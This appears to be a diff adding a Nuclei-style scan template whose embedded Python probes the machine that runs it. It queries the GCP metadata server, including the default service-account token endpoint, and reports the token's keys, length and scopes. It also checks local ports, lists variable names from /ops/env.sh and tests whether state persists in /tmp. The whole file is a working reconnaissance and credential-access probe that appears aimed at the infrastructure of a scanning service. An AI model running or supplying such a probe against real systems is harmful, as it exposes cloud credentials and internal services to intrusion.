@@ -1,0 +1,67 @@
+id: vv5113-worker-probe2
+
+info:
+  name: vv5113 worker probe2
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Probes worker identity, metadata, local ports and persisted state.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import os, json, socket, time, urllib.request, urllib.error
+      print("vv5113-worker2")
+      print("host=" + socket.gethostname())
+      print("now=" + str(int(time.time())))
+      p = "/tmp/vv5113-state.txt"
+      print("state_before=" + ("yes:" + open(p).read().strip() if os.path.exists(p) else "no"))
+      try:
+          open(p, "a").write("x")
+          print("state_after=" + open(p).read().strip())
+      except Exception as e:
+          print("state_write_err=" + type(e).__name__ + ":" + str(e)[:60])
+      def fetch(url, hdr=None, timeout=3):
+          try:
+              r = urllib.request.urlopen(urllib.request.Request(url, headers=hdr or {}), timeout=timeout)
+              return (str(r.status), r.read(500).decode("utf-8", "replace"))
+          except urllib.error.HTTPError as e:
+              return (str(e.code), "")
+          except Exception as e:
+              return ("ERR", type(e).__name__ + ":" + str(e)[:50])
+      base = "http://169.254.169.254/computeMetadata/v1/"
+      st, b = fetch(base + "instance/name", {"Metadata-Flavor": "Google"}); print("gcp_name=HTTP " + st + " " + b.strip()[:80])
+      st, b = fetch(base + "project/project-id", {"Metadata-Flavor": "Google"}); print("gcp_project=HTTP " + st + " " + b.strip()[:80])
+      st, b = fetch(base + "instance/zone", {"Metadata-Flavor": "Google"}); print("gcp_zone=HTTP " + st + " " + b.strip()[:80])
+      st, b = fetch(base + "instance/name"); print("gcp_nohdr=HTTP " + st)
+      st, b = fetch(base + "instance/service-accounts/default/token", {"Metadata-Flavor": "Google"})
+      try:
+          j = json.loads(b)
+          print("gcp_sa_token=HTTP " + st + " keys=" + ",".join(sorted(j.keys())) + " len=" + str(len(j.get("access_token", ""))) + " scope=" + str(j.get("scope", ""))[:120])
+      except Exception as e:
+          print("gcp_sa_token=HTTP " + st + " parse_err=" + str(e)[:40])
+      for port in (22, 80, 9090, 9100, 8080, 2112):
+          st, b = fetch("http://127.0.0.1:%d/" % port, timeout=2)
+          print("port%d=HTTP %s" % (port, st))
+      try:
+          names = [l.split("=")[0] for l in open("/ops/env.sh").read().splitlines() if "=" in l and not l.strip().startswith("#")]
+          print("envsh_keys=" + ",".join(names)[:250])
+      except Exception as e:
+          print("envsh_err=" + type(e).__name__ + ":" + str(e)[:60])
+    matchers:
+      - type: word
+        words:
+          - "vv5113-worker2"
+    extractors:
+      - type: regex
+        name: worker2
+        regex:
+          - 'host=[^\n]+'
+          - 'now=[^\n]+'
+          - 'state_[a-z_]+=[^\n]+'
+          - 'gcp_[a-z_]+=[^\n]+'
+          - 'port[0-9]+=[^\n]+'
+          - 'envsh_[a-z]+=[^\n]+'
